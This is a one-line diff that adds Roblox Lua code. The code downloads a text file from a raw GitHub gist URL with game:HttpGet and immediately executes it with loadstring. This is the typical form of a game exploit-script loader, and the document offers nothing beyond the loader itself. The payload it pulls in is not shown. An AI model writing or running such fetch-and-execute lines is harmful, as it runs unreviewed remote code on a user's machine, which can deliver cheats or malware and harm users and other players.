@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://gist.githubusercontent.com/gagaamza/d5c91e99f7f31e450817c73de16f7e38/raw/855e5a40280cbeb5369d6c8c22243b0c35e9e735/gistfile1.txt"))()
